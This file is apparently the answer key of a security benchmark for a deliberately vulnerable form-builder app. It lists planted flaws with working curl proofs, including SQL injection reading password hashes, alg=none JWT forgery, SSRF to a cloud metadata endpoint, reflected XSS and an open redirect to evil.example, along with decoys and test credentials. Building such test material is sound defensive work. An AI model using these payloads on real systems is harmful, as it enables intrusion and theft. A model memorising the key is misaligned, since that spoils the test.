@@ -1,0 +1,235 @@
+{
+  "app": "sealed2-formstack",
+  "auth": {
+    "loginPath": "/api/auth/login",
+    "loginMethod": "POST",
+    "loginContentType": "application/json",
+    "loginFields": { "email": "email", "password": "password" },
+    "users": [
+      { "email": "alice@formstack.test", "password": "Forms#Alice25", "role": "user" },
+      { "email": "bob@formstack.test", "password": "Forms#Bob25", "role": "user" },
+      { "email": "root@example.com", "password": "Fs-root!2024", "role": "admin" }
+    ]
+  },
+  "vulns": [
+    {
+      "id": "sealed2-formstack-V1",
+      "class": "idor",
+      "severity": "high",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/responses"], "repo": ["server/api/forms/[id]/responses.get.ts"] },
+      "description": "GET /api/forms/:id/responses calls requireUser() but never assertFormAccess(); form ids are public (they are the /f/<id> share links), so any signed-in user reads every submission of any workspace's form (patients' names, phones, complaints).",
+      "proof": "curl -s -b <bob cookie> http://<app>/api/forms/fm_8Kq2xLp9/responses  -> 200 with Weber Physio's 2 patient submissions; GET /api/forms/fm_8Kq2xLp9 as bob -> 404",
+      "requires": "session"
+    },
+    {
+      "id": "sealed2-formstack-V2",
+      "class": "idor",
+      "severity": "medium",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/submissions/star"], "repo": ["server/api/submissions/star.put.ts"] },
+      "description": "PUT /api/submissions/star takes submissionId from the JSON body and updates it with no ownership join, so any user can change (star/unstar) and read back any workspace's submission by sequential id.",
+      "proof": "curl -s -b <bob cookie> -X PUT http://<app>/api/submissions/star -H 'content-type: application/json' -d '{\"submissionId\":1,\"starred\":true}'  -> 200 with Weber Physio's submission 1 incl. its data",
+      "requires": "session",
+      "requiresWrite": true
+    },
+    {
+      "id": "sealed2-formstack-V3",
+      "class": "unauth-api",
+      "severity": "high",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/webhooks/deliveries"], "repo": ["server/api/webhooks/deliveries.get.ts"] },
+      "description": "The webhook delivery log has no requireUser() at all and the formId filter is optional: anyone gets every delivery with full payloads (submission PII) and customers' Zapier/Make hook URLs.",
+      "proof": "curl -s http://<app>/api/webhooks/deliveries  -> 200 with 3 deliveries from both workspaces, no cookie"
+    },
+    {
+      "id": "sealed2-formstack-V4",
+      "class": "mass-assignment",
+      "severity": "high",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/workspaces/"], "repo": ["server/api/workspaces/[id].patch.ts"] },
+      "description": "Workspace settings PATCH checks the owner role, then db.update(workspaces).set({ ...body }): an owner on the free plan can set plan 'business', seatLimit or ownerId (billing bypass, ownership transfer).",
+      "proof": "curl -s -b <bob cookie> -X PATCH http://<app>/api/workspaces/2 -H 'content-type: application/json' -d '{\"plan\":\"business\",\"seatLimit\":999}'  -> 200 {workspace:{plan:'business',seatLimit:999}}",
+      "requires": "session",
+      "requiresWrite": true
+    },
+    {
+      "id": "sealed2-formstack-V5",
+      "class": "weak-jwt",
+      "severity": "critical",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/admin/", "fs_token", "jwt", "JWT"], "repo": ["server/middleware/admin.ts"] },
+      "description": "The /api/admin/* gate uses jwt.decode() (no signature check) on the fs_token cookie and only looks at payload.role; the admin handlers trust it. Any unsigned/alg=none or re-signed token with role 'admin' gets the admin API (every user and workspace).",
+      "proof": "Cookie fs_token=<base64url({\"alg\":\"none\",\"typ\":\"JWT\"})>.<base64url({\"sub\":\"2\",\"role\":\"admin\"})>.  -> GET /api/admin/users 200 (the same token on /api/me is 401)",
+      "requires": "session"
+    },
+    {
+      "id": "sealed2-formstack-V6",
+      "class": "ssrf",
+      "severity": "high",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/utils/favicon"], "repo": ["server/api/utils/favicon.get.ts"] },
+      "description": "Favicon helper does $fetch.raw(url) on any ?url= with no auth and no destination check and streams the response body back with its content type (internal services, metadata endpoint, and Nitro's own internal routes for relative paths).",
+      "proof": "curl -s 'http://<app>/api/utils/favicon?url=http://169.254.169.254/latest/meta-data/'  -> fetched server-side and returned, no cookie"
+    },
+    {
+      "id": "sealed2-formstack-V7",
+      "class": "open-redirect",
+      "severity": "medium",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["thanks?redirect", "/thanks"], "repo": ["server/routes/f/[id]/thanks.get.ts"] },
+      "description": "/f/:id/thanks?redirect= is passed straight to sendRedirect, on the product's own trusted domain.",
+      "proof": "curl -si 'http://<app>/f/fm_Wd5hR1yQ/thanks?redirect=https://evil.example/'  -> 302 Location: https://evil.example/"
+    },
+    {
+      "id": "sealed2-formstack-V8",
+      "class": "xss",
+      "severity": "high",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/embed/"], "repo": ["server/routes/embed/[id].get.ts"] },
+      "description": "The embed route builds HTML with a template string and puts ?title= unescaped into <title> and <h1>: reflected XSS on the app's origin (where the fs_token session lives).",
+      "proof": "curl -s 'http://<app>/embed/fm_Wd5hR1yQ?title=%3Cscript%3Ealert(1)%3C/script%3E'  -> body contains <script>alert(1)</script> twice, text/html"
+    },
+    {
+      "id": "sealed2-formstack-V9",
+      "class": "exposed-file",
+      "severity": "high",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["dump.sql"], "repo": ["public/dump.sql"] },
+      "description": "A SQLite dump made during a server move was left in public/, which Nuxt serves at the site root: users with bcrypt hashes, workspaces and patient submissions.",
+      "proof": "curl -s http://<app>/dump.sql  -> 200 'INSERT INTO users VALUES(1,'root@example.com',...'"
+    },
+    {
+      "id": "sealed2-formstack-V10",
+      "class": "sqli",
+      "severity": "critical",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/forms/search"], "repo": ["server/api/forms/search.get.ts"] },
+      "description": "Form search builds SQL with sql.raw() and a template literal around ?q=; the SQLite error is returned in statusMessage. A quote errors ('unrecognized token'), `x' OR 1=1--` lists every workspace's forms, UNION SELECT reads users.password_hash.",
+      "proof": "curl -s -b <alice cookie> \"http://<app>/api/forms/search?q=zz'%20UNION%20SELECT%20email,%20password_hash%20FROM%20users--\"  -> forms list containing all users' emails and hashes",
+      "requires": "session"
+    },
+    {
+      "id": "sealed2-formstack-V11",
+      "class": "hardcoded-secret",
+      "severity": "critical",
+      "surfaces": ["repo"],
+      "where": { "repo": ["nuxt.config.ts"] },
+      "description": "runtimeConfig.jwtSecret falls back to a committed random-looking 64-character string, and production does not set NUXT_JWT_SECRET: anyone with the repo can sign valid fs_token JWTs for any user id.",
+      "proof": "nuxt.config.ts: jwtSecret: process.env.NUXT_JWT_SECRET || '<64-char literal>'"
+    }
+  ],
+  "safe": [
+    {
+      "id": "sealed2-formstack-D1",
+      "class": "idor",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/forms/fm_"], "repo": ["server/api/forms/[id].get.ts", "server/utils/access.ts"] },
+      "description": "Form detail goes through assertFormAccess() (form -> workspace_members for the user): 404 for other workspaces' forms."
+    },
+    {
+      "id": "sealed2-formstack-D2",
+      "class": "unauth-api",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/public/forms/"], "repo": ["server/api/public/forms/[id].get.ts"] },
+      "description": "Public form schema (title, description, field list) for published forms only, by design; drafts are 404."
+    },
+    {
+      "id": "sealed2-formstack-D3",
+      "class": "unauth-api",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/submit"], "repo": ["server/api/public/forms/[id]/submit.post.ts"] },
+      "description": "Anonymous submission endpoint by design; the body is validated against the form's own fields with a strict zod object."
+    },
+    {
+      "id": "sealed2-formstack-D4",
+      "class": "missing-authz",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/workspaces/"], "repo": ["server/api/workspaces/[id].delete.ts", "server/utils/access.ts"] },
+      "description": "Deleting a workspace requires assertWorkspaceRole(owner): 404 for non-members, 403 for editors."
+    },
+    {
+      "id": "sealed2-formstack-D5",
+      "class": "mass-assignment",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/forms/fm_"], "repo": ["server/api/forms/[id].patch.ts"] },
+      "description": "Form PATCH uses readValidatedBody with a .strict() zod schema: unknown keys such as workspaceId are rejected with 400."
+    },
+    {
+      "id": "sealed2-formstack-D6",
+      "class": "idor",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/submissions/1", "/api/submissions/2", "/api/submissions/3", "/api/submissions/4", "/api/submissions/5"], "repo": ["server/api/submissions/[id].get.ts", "server/utils/access.ts"] },
+      "description": "Submission detail joins submission -> form -> workspace_members(user): 404 for other workspaces."
+    },
+    {
+      "id": "sealed2-formstack-D7",
+      "class": "sqli",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/stats"], "repo": ["server/api/stats.get.ts"] },
+      "description": "drizzle sql`` tagged template: ${} values are bound parameters."
+    },
+    {
+      "id": "sealed2-formstack-D8",
+      "class": "open-redirect",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/auth/callback"], "repo": ["server/routes/auth/callback.get.ts"] },
+      "description": "next= must be a single-slash relative path; otherwise /dashboard."
+    },
+    {
+      "id": "sealed2-formstack-D9",
+      "class": "insecure-cookie",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["fs_token"], "repo": ["server/utils/auth.ts"] },
+      "description": "fs_token is set HttpOnly, Secure, SameSite=Lax, Path=/, 7-day Max-Age."
+    },
+    {
+      "id": "sealed2-formstack-D10",
+      "class": "hardcoded-secret",
+      "surfaces": ["repo"],
+      "where": { "repo": [".env.example", "drizzle.config.ts"] },
+      "description": "Placeholders only (generate-a-long-random-string, pk_test_xxx...) and a local SQLite path."
+    },
+    {
+      "id": "sealed2-formstack-D11",
+      "class": "client-secret",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["stripe", "pk_live", "__NUXT__"], "repo": ["nuxt.config.ts"] },
+      "description": "Stripe publishable key in runtimeConfig.public (window.__NUXT__.config) is meant to be public."
+    },
+    {
+      "id": "sealed2-formstack-D12",
+      "class": "ssrf",
+      "surfaces": ["repo"],
+      "where": { "repo": ["server/utils/webhooks.ts"] },
+      "description": "Webhook delivery to user-configured URLs goes through assertPublicUrl(): http(s) only, DNS resolved, private/loopback/link-local ranges refused, redirects not followed."
+    },
+    {
+      "id": "sealed2-formstack-D13",
+      "class": "unauth-api",
+      "surfaces": ["live", "repo"],
+      "where": { "live": ["/api/me", "/api/forms", "/api/stats"], "repo": ["server/utils/auth.ts"] },
+      "description": "requireUser() verifies the JWT signature (HS256 only) and loads the user: 401 without a valid token on every private route except the two planted ones."
+    }
+  ],
+  "accepted": [
+    {
+      "id": "sealed2-formstack-A1",
+      "class": "insecure-headers",
+      "where": { "live": ["Content-Security-Policy", "X-Frame-Options", "X-Content-Type-Options", "Strict-Transport-Security", "Referrer-Policy", "Permissions-Policy", "Cross-Origin-Opener-Policy"], "repo": ["nuxt.config.ts"] },
+      "description": "No security headers configured (no routeRules headers, no nuxt-security)."
+    },
+    {
+      "id": "sealed2-formstack-A2",
+      "class": "csrf",
+      "where": { "live": ["/api/auth/logout", "/api/auth/login", "/api/submissions/star", "/api/workspaces/"], "repo": ["server/api/auth/logout.post.ts"] },
+      "description": "No CSRF tokens; the session cookie is SameSite=Lax, so cross-site POST/PUT/PATCH do not carry it."
+    },
+    {
+      "id": "sealed2-formstack-A3",
+      "class": "other",
+      "where": { "live": ["/api/auth/login"], "repo": ["server/api/auth/login.post.ts"] },
+      "description": "No rate limiting on login."
+    }
+  ]
+}
